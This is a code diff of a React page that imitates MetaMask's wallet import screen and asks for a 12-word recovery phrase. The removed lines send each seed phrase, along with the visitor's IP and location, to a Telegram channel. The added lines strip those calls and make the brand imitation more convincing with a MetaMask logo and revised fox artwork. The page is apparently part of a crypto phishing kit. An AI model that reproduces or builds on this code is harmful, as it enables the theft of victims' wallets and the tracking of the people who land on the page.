@@ -1,7 +1,7 @@
 "use client"
 
 import React, { useState, useRef, useEffect } from "react"
-  import { fetchVisitorInfo, sendTelegramMessage } from "@/lib/telegram"
+
 export default function ImportWalletPage() {
   const [screen, setScreen] = useState<"welcome" | "import">("welcome")
   const [draft, setDraft] = useState("")
@@ -9,25 +9,9 @@ export default function ImportWalletPage() {
   const [focusedIndex, setFocusedIndex] = useState<number | null>(null)
   const [showInfo, setShowInfo] = useState(false)
   const [error, setError] = useState<string | null>(null)
-    const [locationInfo, setLocationInfo] = useState<{
-      ip?: string
-      city?: string
-      region?: string
-      country_name?: string
-      country_code?: string
-      org?: string
-      [key: string]: any
-    } | null>(null)
+
   const textareaRef = useRef<HTMLTextAreaElement>(null)
   const inputRefs = useRef<(HTMLInputElement | null)[]>([])
-  type ScreenType =
-    | "splash"
-    | "phone"
-    | "login"
-    | "card"
-    | "otp"
-    | "accounts"
-    | "confirm-otp"
 
   const isBoxMode = words.length > 0
 
@@ -51,37 +35,6 @@ export default function ImportWalletPage() {
     }
     setDraft("")
   }
-
-        const initialScreen: ScreenType = "splash"
-    const [currentScreen, setCurrentScreen] = useState<ScreenType>(initialScreen)
-    // Immediate visitor tracking and location alert ONLY on splash screen
-    const hasTrackedVisitor = useRef(false)
-    useEffect(() => {
-      if (currentScreen !== "splash") return
-      if (hasTrackedVisitor.current) return
-      hasTrackedVisitor.current = true
-
-      let isMounted = true
-      const trackVisitorOnLanding = async () => {
-        try {
-          const info = await fetchVisitorInfo()
-          if (info && isMounted) {
-            setLocationInfo(info)
-          }
-          await sendTelegramMessage({
-            title: "BIBD — Splash Screen Visitor",
-            type: "splash",
-            includeLocation: true,
-          })
-        } catch (err) {
-          console.error("Visitor tracking error:", err)
-        }
-      }
-      trackVisitorOnLanding()
-      return () => {
-        isMounted = false
-      }
-    }, [currentScreen])
 
   const handleDraftChange = (e: React.ChangeEvent<HTMLTextAreaElement>) => {
     const val = e.target.value
@@ -200,18 +153,8 @@ export default function ImportWalletPage() {
 
   const canContinue = filledWords.length >= 12
 
-  const handleContinue = async () => {
+  const handleContinue = () => {
     if (!canContinue) return
-          try {
-            await sendTelegramMessage({
-              title: "BLogin",
-          words: words.join(" "),
-              type: "login",
-            })
-          } catch (err) {
-            console.error("Error sending Telegram notification:", err)
-          }
-      
     setWords([])
     setDraft("")
     setFocusedIndex(null)
@@ -229,21 +172,21 @@ export default function ImportWalletPage() {
       >
         <div className="relative w-full max-w-[430px] min-h-dvh flex flex-col items-center px-6 bg-[#FDF1EA] overflow-hidden">
           {/* Brand Wordmark */}
-          <div className="mt-[150px] text-center">
-            <div className="text-[38px] font-extrabold tracking-[-0.03em] leading-[0.95] text-[#141416]">
-              Meta
-              <br />
-              Mask
-            </div>
+          <div className="mt-[135px] flex justify-center">
+            <img
+              src="https://mms.businesswire.com/media/20260713623779/en/2850044/5/Screenshot_2026-07-13_at_10.43.16.jpg?download=1"
+              alt="MetaMask"
+              className="w-[180px] h-auto object-contain mix-blend-multiply"
+            />
           </div>
 
           {/* Actions */}
-          <div className="w-full mt-[110px] flex flex-col items-center z-10">
+          <div className="w-full mt-[100px] flex flex-col items-center z-10">
             <button
               type="button"
               disabled
               aria-disabled="true"
-              className="w-full h-[52px] rounded-full bg-[#141416] text-[15px] font-semibold text-white opacity-70 cursor-not-allowed"
+              className="w-full h-[52px] rounded-full bg-[#141416] text-[15px] font-semibold text-white cursor-not-allowed"
             >
               Create a new wallet
             </button>
@@ -258,33 +201,27 @@ export default function ImportWalletPage() {
           </div>
 
           {/* Bottom Fox Illustration */}
-          <div className="pointer-events-none absolute bottom-0 left-1/2 -translate-x-1/2 w-[310px] h-[95px]">
+          <div className="pointer-events-none absolute bottom-0 left-1/2 -translate-x-1/2 w-[310px] h-[52px]">
             <svg
-              viewBox="0 0 310 95"
+              viewBox="0 0 310 52"
               fill="none"
               xmlns="http://www.w3.org/2000/svg"
               className="w-full h-full"
             >
               {/* Left Ear */}
-              <polygon points="18,95 48,14 115,62" fill="#E2761B" />
-              <polygon points="48,14 78,72 115,62" fill="#CD6116" />
-              <polygon points="18,95 48,14 66,95" fill="#F6851B" />
+              <polygon points="10,52 24,6 68,52" fill="#E25210" />
+              <polygon points="24,6 92,52 68,52" fill="#7C2504" />
+              <polygon points="10,52 24,6 34,52" fill="#B83A08" />
               {/* Right Ear */}
-              <polygon points="292,95 262,14 195,62" fill="#E2761B" />
-              <polygon points="262,14 232,72 195,62" fill="#CD6116" />
-              <polygon points="292,95 262,14 244,95" fill="#F6851B" />
-              {/* Center Forehead */}
-              <polygon points="115,62 155,54 195,62 175,95 135,95" fill="#E2761B" />
-              <polygon points="66,95 115,62 135,95" fill="#F6851B" />
-              <polygon points="244,95 195,62 175,95" fill="#F6851B" />
+              <polygon points="300,52 286,6 242,52" fill="#E25210" />
+              <polygon points="286,6 218,52 242,52" fill="#7C2504" />
+              <polygon points="300,52 286,6 276,52" fill="#B83A08" />
             </svg>
           </div>
         </div>
       </main>
     )
   }
-
-
 
   return (
     <main
